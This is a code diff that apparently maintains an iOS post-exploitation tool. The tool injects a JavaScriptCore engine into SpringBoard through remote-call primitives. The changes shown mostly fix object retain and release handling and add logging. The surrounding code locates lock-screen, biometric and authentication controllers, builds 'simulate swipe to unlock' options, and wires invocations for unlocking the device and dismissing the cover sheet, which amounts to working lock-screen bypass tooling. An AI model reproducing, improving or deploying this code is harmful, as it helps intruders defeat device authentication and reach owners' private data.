@@ -194,35 +194,47 @@ static uint64_t flx_coversheet_presentation_manager(void) {
     uint64_t mgr = 0;
     if (flx_obj_ok(cls)) {
         if (flx_responds(cls, "sharedInstanceForMainDisplayIfExists")) {
-            mgr = rl_m(cls, "sharedInstanceForMainDisplayIfExists", 0);
+            mgr = rl_m_retained(cls, "sharedInstanceForMainDisplayIfExists", 0);
         }
         if (!flx_obj_ok(mgr) && flx_responds(cls, "sharedInstanceForMainDisplay")) {
-            mgr = rl_m(cls, "sharedInstanceForMainDisplay", 0);
+            rl_release_later(mgr);
+            mgr = rl_m_retained(cls, "sharedInstanceForMainDisplay", 0);
         }
         if (!flx_obj_ok(mgr) && flx_responds(cls, "sharedInstance")) {
-            mgr = rl_m(cls, "sharedInstance", 0);
+            rl_release_later(mgr);
+            mgr = rl_m_retained(cls, "sharedInstance", 0);
         }
     }
     if (!flx_obj_ok(mgr)) {
+        rl_release_later(mgr);
+        mgr = 0;
         uint64_t appCls = rl_class("UIApplication");
-        uint64_t app = appCls ? rl_m(appCls, "sharedApplication", 0) : 0;
-        uint64_t scenes = flx_responds(app, "connectedScenes") ? rl_m(app, "connectedScenes", 0) : 0;
-        uint64_t arr = flx_responds(scenes, "allObjects") ? rl_m(scenes, "allObjects", 0) : 0;
+        uint64_t app = appCls ? rl_m_retained(appCls, "sharedApplication", 0) : 0;
+        uint64_t scenes = flx_responds(app, "connectedScenes") ? rl_m_retained(app, "connectedScenes", 0) : 0;
+        uint64_t arr = flx_responds(scenes, "allObjects") ? rl_m_retained(scenes, "allObjects", 0) : 0;
         uint64_t n = arr ? rl_m(arr, "count", 0) : 0;
         for (uint64_t i = 0; i < n && !flx_obj_ok(mgr); i++) {
-            uint64_t sc = rl_m(arr, "objectAtIndex:", 1, i);
+            uint64_t sc = rl_m_retained(arr, "objectAtIndex:", 1, i);
             if (flx_responds(sc, "coverSheetPresentationManager")) {
-                mgr = rl_m(sc, "coverSheetPresentationManager", 0);
+                mgr = rl_m_retained(sc, "coverSheetPresentationManager", 0);
             }
             if (!flx_obj_ok(mgr) && flx_responds(sc, "_sbWindowScene")) {
-                uint64_t sbws = rl_m(sc, "_sbWindowScene", 0);
+                rl_release_later(mgr);
+                uint64_t sbws = rl_m_retained(sc, "_sbWindowScene", 0);
                 if (flx_responds(sbws, "coverSheetPresentationManager")) {
-                    mgr = rl_m(sbws, "coverSheetPresentationManager", 0);
+                    mgr = rl_m_retained(sbws, "coverSheetPresentationManager", 0);
+                } else {
+                    mgr = 0;
                 }
+                rl_release_later(sbws);
             }
+            rl_release_later(sc);
         }
+        rl_release_later(arr);
+        rl_release_later(scenes);
+        rl_release_later(app);
     }
-    return mgr;
+    return mgr; // +1 retained (or 0); caller releases
 }
 
 static uint64_t flx_assoc_get(uint64_t owner, const char *keyName) {
@@ -263,8 +275,9 @@ static void flx_remove_assoc_observer(uint64_t owner, const char *keyName) {
     uint64_t obs = flx_assoc_get(owner, keyName);
     if (flx_obj_ok(obs)) {
         uint64_t centerCls = rl_class("NSNotificationCenter");
-        uint64_t center = centerCls ? rl_m(centerCls, "defaultCenter", 0) : 0;
+        uint64_t center = centerCls ? rl_m_retained(centerCls, "defaultCenter", 0) : 0;
         if (flx_responds(center, "removeObserver:")) rl_m(center, "removeObserver:", 1, obs);
+        rl_release_later(center);
     }
     flx_assoc_set(owner, keyName, 0);
 }
@@ -274,15 +287,19 @@ static BOOL flx_register_assoc_observer(uint64_t owner, const char *keyName, uin
     if (!flx_obj_ok(owner) || !flx_obj_ok(observer) || !names || !count) return NO;
     flx_remove_assoc_observer(owner, keyName);
     uint64_t centerCls = rl_class("NSNotificationCenter");
-    uint64_t center = centerCls ? rl_m(centerCls, "defaultCenter", 0) : 0;
+    uint64_t center = centerCls ? rl_m_retained(centerCls, "defaultCenter", 0) : 0;
     uint64_t invokeSel = rl_sel("invoke");
-    if (!flx_obj_ok(center) || !invokeSel || !flx_responds(center, "addObserver:selector:name:object:")) return NO;
+    if (!flx_obj_ok(center) || !invokeSel || !flx_responds(center, "addObserver:selector:name:object:")) {
+        rl_release_later(center);
+        return NO;
+    }
     for (size_t i = 0; i < count; i++) {
         uint64_t nstr = flx_nsstr(names[i]);
         if (!nstr) continue;
         rl_m(center, "addObserver:selector:name:object:", 4, observer, invokeSel, nstr, 0ull);
         rl_release_later(nstr);
     }
+    rl_release_later(center);
     flx_assoc_set(owner, keyName, observer);
     return YES;
 }
@@ -322,11 +339,12 @@ static BOOL flx_schedule_invocation_timer(uint64_t owner, const char *keyName, d
     }
 
     uint64_t rlCls = rl_class("NSRunLoop");
-    uint64_t loop = flx_responds(rlCls, "mainRunLoop") ? rl_m(rlCls, "mainRunLoop", 0) : 0;
+    uint64_t loop = flx_responds(rlCls, "mainRunLoop") ? rl_m_retained(rlCls, "mainRunLoop", 0) : 0;
     uint64_t mode = flx_nsstr("kCFRunLoopCommonModes");
     if (flx_obj_ok(loop) && mode && flx_responds(loop, "addTimer:forMode:")) {
         rl_m(loop, "addTimer:forMode:", 2, timer, mode);
     }
+    rl_release_later(loop);
     rl_release_later(mode);
 
     flx_assoc_set(owner, keyName, timer);
@@ -394,7 +412,9 @@ static BOOL flx_export_js_protocol(uint64_t jsExportProto, const char *protoName
 
     uint64_t psT = 0; uint32_t *psL = rl_scratch(8, &psT);
     rl_c("memcpy", 3, psT, proto + 0x40, 4ull);
-    if (extCount > 0 && *psL >= 0x50) {
+    uint32_t protoSize = *psL;
+    rl_log(@"[FLX] protocol %s size=0x%x ext=%zu", protoName, protoSize, extCount);
+    if (extCount > 0 && protoSize >= 0x50 && protoSize <= 0x200) {
         uint64_t extArr = rl_c("calloc", 2, (uint64_t)extCount, 8ull);
         if (extArr) {
             uint64_t extBufT = 0; void *extBufL = rl_scratch(extCount * 8, &extBufT);
@@ -430,9 +450,10 @@ static uint64_t flx_unlock_options(BOOL simulateSwipe) {
     uint64_t opt = dictCls ? rl_m_retained(dictCls, "dictionary", 0) : 0;
     if (!flx_obj_ok(opt)) return 0;
     if (simulateSwipe) {
-        uint64_t num = rl_m(rl_class("NSNumber"), "numberWithBool:", 1, 1ull);
+        uint64_t num = rl_m_retained(rl_class("NSNumber"), "numberWithBool:", 1, 1ull);
         uint64_t key = flx_nsstr("SBUIUnlockOptionsSimulateSwipeToUnlock");
         if (flx_val_ok(num) && key) rl_m(opt, "setObject:forKey:", 2, num, key);
+        rl_release_later(num);
         rl_release_later(key);
     }
     return opt; // +1 retained
@@ -496,16 +517,19 @@ static BOOL flx_update_existing(uint64_t manager, BOOL pulse, double retrySecond
     if (!flx_obj_ok(jsCtx) || !flx_obj_ok(jsTimer)) return NO;
 
     uint64_t numCls = rl_class("NSNumber");
-    uint64_t pulseNum = numCls ? rl_m(numCls, "numberWithBool:", 1, pulse ? 1ull : 0ull) : 0;
+    uint64_t pulseNum = numCls ? rl_m_retained(numCls, "numberWithBool:", 1, pulse ? 1ull : 0ull) : 0;
     long long ms = llround(retrySeconds * 1000.0);
-    uint64_t gapNum = numCls ? rl_m(numCls, "numberWithLongLong:", 1, (uint64_t)ms) : 0;
+    uint64_t gapNum = numCls ? rl_m_retained(numCls, "numberWithLongLong:", 1, (uint64_t)ms) : 0;
     flx_js_set_global(jsCtx, "cfgPulse", pulseNum);
     flx_js_set_global(jsCtx, "retryGapMs", gapNum);
+    rl_release_later(pulseNum);
+    rl_release_later(gapNum);
     rl_log(@"[FLX] updated config pulse=%d retryMs=%lld", pulse, ms);
     return YES;
 }
 
 static BOOL flx_install_in_session(uint64_t manager, BOOL pulse, double retrySeconds) {
+    rl_log(@"[FLX] installing in-SpringBoard engine");
     rl_c("dlopen", 2, rl_cstr("/System/Library/Frameworks/JavaScriptCore.framework/JavaScriptCore"), (uint64_t)RTLD_NOW);
     uint64_t jsCtxCls = rl_class("JSContext");
     uint64_t jsExportProto = rl_c("objc_getProtocol", 1, rl_cstr("JSExport"));
@@ -516,10 +540,12 @@ static BOOL flx_install_in_session(uint64_t manager, BOOL pulse, double retrySec
 
     uint64_t resource = flx_shared_instance("SBUIBiometricResource");
     uint64_t userAuth = flx_user_auth_controller(manager);
-    uint64_t coord = flx_responds(manager, "biometricAuthenticationCoordinator") ? rl_m(manager, "biometricAuthenticationCoordinator", 0) : 0;
-    uint64_t cover = flx_responds(manager, "coverSheetViewController") ? rl_m(manager, "coverSheetViewController", 0) : 0;
-    uint64_t env = flx_responds(manager, "lockScreenEnvironment") ? rl_m(manager, "lockScreenEnvironment", 0) : 0;
+    uint64_t coord = flx_responds(manager, "biometricAuthenticationCoordinator") ? rl_m_retained(manager, "biometricAuthenticationCoordinator", 0) : 0;
+    uint64_t cover = flx_responds(manager, "coverSheetViewController") ? rl_m_retained(manager, "coverSheetViewController", 0) : 0;
+    uint64_t env = flx_responds(manager, "lockScreenEnvironment") ? rl_m_retained(manager, "lockScreenEnvironment", 0) : 0;
     uint64_t csMgr = flx_coversheet_presentation_manager();
+    rl_log(@"[FLX] objects mgr=0x%llx ua=0x%llx coord=0x%llx cover=0x%llx env=0x%llx csMgr=0x%llx bio=0x%llx",
+           manager, userAuth, coord, cover, env, csMgr, resource);
 
     BOOL hasAuth =
         (flx_obj_ok(userAuth) && flx_responds(userAuth, "isAuthenticated")) ||
@@ -528,11 +554,13 @@ static BOOL flx_install_in_session(uint64_t manager, BOOL pulse, double retrySec
         (flx_obj_ok(env) && flx_responds(env, "isAuthenticated"));
     if (!hasAuth) {
         rl_log(@"[FLX] no authentication state accessor found on SpringBoard");
+        rl_release_later(coord); rl_release_later(cover); rl_release_later(env); rl_release_later(csMgr);
         return NO;
     }
 
     const char *const kInvMethods[] = { "invoke" };
     if (!flx_export_js_protocol(jsExportProto, "JinsbFLXJSV2Inv", rl_class("NSInvocation"), NULL, 0, kInvMethods, 1)) {
+        rl_release_later(coord); rl_release_later(cover); rl_release_later(env); rl_release_later(csMgr);
         return NO;
     }
 
@@ -593,6 +621,7 @@ static BOOL flx_install_in_session(uint64_t manager, BOOL pulse, double retrySec
         rl_release_later(invUnlock); rl_release_later(invUnlockEmpty);
         rl_release_later(invCoverDismiss); rl_release_later(invMesa);
         rl_release_later(invRetryOff); rl_release_later(invRetryOn);
+        rl_release_later(coord); rl_release_later(cover); rl_release_later(env); rl_release_later(csMgr);
         rl_log(@"[FLX] no unlock path available on SpringBoard");
         return NO;
     }
@@ -604,13 +633,14 @@ static BOOL flx_install_in_session(uint64_t manager, BOOL pulse, double retrySec
         rl_release_later(invUnlock); rl_release_later(invUnlockEmpty);
         rl_release_later(invCoverDismiss); rl_release_later(invMesa);
         rl_release_later(invRetryOff); rl_release_later(invRetryOn);
+        rl_release_later(coord); rl_release_later(cover); rl_release_later(env); rl_release_later(csMgr);
         return NO;
     }
 
     uint64_t numCls = rl_class("NSNumber");
-    uint64_t pulseNum = numCls ? rl_m(numCls, "numberWithBool:", 1, pulse ? 1ull : 0ull) : 0;
+    uint64_t pulseNum = numCls ? rl_m_retained(numCls, "numberWithBool:", 1, pulse ? 1ull : 0ull) : 0;
     long long ms = llround(retrySeconds * 1000.0);
-    uint64_t gapNum = numCls ? rl_m(numCls, "numberWithLongLong:", 1, (uint64_t)ms) : 0;
+    uint64_t gapNum = numCls ? rl_m_retained(numCls, "numberWithLongLong:", 1, (uint64_t)ms) : 0;
 
     flx_js_set_global(jsCtx, "mgr", manager);
     flx_js_set_global(jsCtx, "userAuth", userAuth);
@@ -630,6 +660,8 @@ static BOOL flx_install_in_session(uint64_t manager, BOOL pulse, double retrySec
     flx_js_set_global(jsCtx, "invRetryOff", invRetryOff);
     flx_js_set_global(jsCtx, "invRetryOn", invRetryOn);
 
+    rl_release_later(pulseNum); rl_release_later(gapNum);
+    rl_release_later(coord); rl_release_later(cover); rl_release_later(env); rl_release_later(csMgr);
     rl_release_later(invIntent3); rl_release_later(invIntent2);
     rl_release_later(invUnlock); rl_release_later(invUnlockEmpty);
     rl_release_later(invCoverDismiss); rl_release_later(invMesa);
@@ -640,35 +672,50 @@ static BOOL flx_install_in_session(uint64_t manager, BOOL pulse, double retrySec
     rl_release_later(jsStr);
 
     uint64_t fnKey = flx_nsstr("flxTick");
-    uint64_t jsFn = fnKey ? rl_m(jsCtx, "objectForKeyedSubscript:", 1, fnKey) : 0;
+    uint64_t jsFn = fnKey ? rl_m_retained(jsCtx, "objectForKeyedSubscript:", 1, fnKey) : 0;
     rl_release_later(fnKey);
 
-    uint64_t emptyArr = rl_m(rl_class("NSArray"), "array", 0);
+    uint64_t emptyArr = rl_m_retained(rl_class("NSArray"), "array", 0);
     if (!flx_obj_ok(jsFn) || !flx_obj_ok(emptyArr)) {
+        rl_log(@"[FLX] missing flxTick or emptyArr");
+        rl_release_later(jsFn);
+        rl_release_later(emptyArr);
         rl_release_later(jsCtx);
         return NO;
     }
 
-    uint64_t initRes = rl_m(jsFn, "callWithArguments:", 1, emptyArr);
-    uint64_t jsExc = rl_m(jsCtx, "exception", 0);
+    uint64_t initRes = rl_m_retained(jsFn, "callWithArguments:", 1, emptyArr);
+    uint64_t jsExc = rl_m_retained(jsCtx, "exception", 0);
     if (flx_obj_ok(jsExc)) {
-        uint64_t es = rl_m(jsExc, "toString", 0);
+        uint64_t es = rl_m_retained(jsExc, "toString", 0);
         uint64_t u8 = es ? rl_m(es, "UTF8String", 0) : 0;
-        rl_log(@"[FLX] JS exception: %@", u8 ? rl_string(u8) : @"unknown");
+        NSString *excText = u8 ? rl_string(u8) : nil;
+        rl_log(@"[FLX] JS exception: %@", excText ?: @"unknown");
+        rl_release_later(es);
+        rl_release_later(jsExc);
+        rl_release_later(initRes);
+        rl_release_later(emptyArr);
+        rl_release_later(jsFn);
         rl_release_later(jsCtx);
         return NO;
     }
+    rl_release_later(jsExc);
 
     NSString *stateStr = @"?";
     if (flx_obj_ok(initRes)) {
-        uint64_t rs = rl_m(initRes, "toString", 0);
+        uint64_t rs = rl_m_retained(initRes, "toString", 0);
         uint64_t u8 = rs ? rl_m(rs, "UTF8String", 0) : 0;
         if (u8) stateStr = rl_string(u8) ?: @"?";
+        rl_release_later(rs);
     }
+    rl_release_later(initRes);
 
     FLXInvArg tickArgs[] = { { &emptyArr, sizeof(emptyArr) } };
     uint64_t tickInv = flx_invocation(jsFn, "callWithArguments:", tickArgs, 1);
+    rl_release_later(emptyArr);
+    rl_release_later(jsFn);
     if (!flx_obj_ok(tickInv)) {
+        rl_log(@"[FLX] failed to build tickInv");
         rl_release_later(jsCtx);
         return NO;
     }
